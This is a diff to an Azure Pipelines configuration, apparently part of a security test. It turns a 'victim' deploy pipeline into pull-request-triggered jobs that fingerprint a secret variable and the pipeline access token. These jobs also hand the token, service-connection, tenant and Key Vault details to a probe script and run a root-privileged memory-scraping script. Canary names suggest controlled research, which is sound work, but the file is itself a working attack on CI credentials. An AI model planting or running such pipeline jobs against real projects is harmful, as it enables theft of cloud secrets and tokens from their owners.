@@ -1,17 +1,49 @@
-# msobb R-1-1 victim pipeline
-trigger:
-- main
+# msobb R-1-1 test branch MSOBB-R11R1B-4cca60-Soidc
+trigger: none
 pr:
   branches:
     include: [main]
 pool:
   vmImage: ubuntu-latest
-steps:
-- checkout: none
-- task: AzureCLI@2
-  displayName: victim-deploy
-  inputs:
-    azureSubscription: msobb-gh-wif
-    scriptType: bash
-    scriptLocation: inlineScript
-    inlineScript: echo "MSOBB-R11-VICTIM rg=$(az group show -n msobb-r11-rg --query name -o tsv) isFork=$(System.PullRequest.IsFork) reason=$(Build.Reason)"
+jobs:
+- job: info
+  steps:
+  - checkout: none
+  - bash: |
+      h=$(printf %s "$SV" | sha256sum | cut -c1-64)
+      echo "MSOBB-R11R1B-4cca60-Soidc|INFO reason=$(Build.Reason) isFork=$(System.PullRequest.IsFork) prSrcRepo=$(System.PullRequest.SourceRepositoryURI) prNum=$(System.PullRequest.PullRequestNumber) srcBranch=$(Build.SourceBranch) build=$(Build.BuildId) requestedFor=$(Build.RequestedFor) plain=$(MSOBB_PLAINVAR) secvarLen=${#SV} secvarSha=$h tokLen=${#AT}"
+    env:
+      SV: $(MSOBB_SECVAR)
+      AT: $(System.AccessToken)
+- job: oidc_route
+  steps:
+  - checkout: self
+  - bash: python3 probe.py
+    env:
+      MARK: MSOBB-R11R1B-4cca60-Soidc-OIDC
+      SYSTEM_ACCESSTOKEN: $(System.AccessToken)
+      COLL: $(System.CollectionUri)
+      PROJ: $(System.TeamProjectId)
+      PLAN: $(System.PlanId)
+      JOB: $(System.JobId)
+      SC_ID: 7545a3ce-986c-4590-9f19-e0b56deabfa1
+      CLIENT_ID: 0f3dadfe-d5a2-4677-b4d3-3bf0d08d5023
+      TENANT_ID: a44ae8b3-f228-4f51-b420-8013279cffb4
+      KV_URI: https://msobbr1134a799eb.vault.azure.net/
+      KV_SECRET: msobb-r11-canary
+- job: mem_scrape
+  steps:
+  - checkout: self
+  - bash: sudo -E python3 scrape.py
+    env:
+      MARK: MSOBB-R11R1B-4cca60-Soidc-MEM
+      COLL: $(System.CollectionUri)
+      PROJ: $(System.TeamProjectId)
+      PLAN: $(System.PlanId)
+      JOB: $(System.JobId)
+      SC_ID: 7545a3ce-986c-4590-9f19-e0b56deabfa1
+      CLIENT_ID: 0f3dadfe-d5a2-4677-b4d3-3bf0d08d5023
+      TENANT_ID: a44ae8b3-f228-4f51-b420-8013279cffb4
+      KV_URI: https://msobbr1134a799eb.vault.azure.net/
+      KV_SECRET: msobb-r11-canary
+
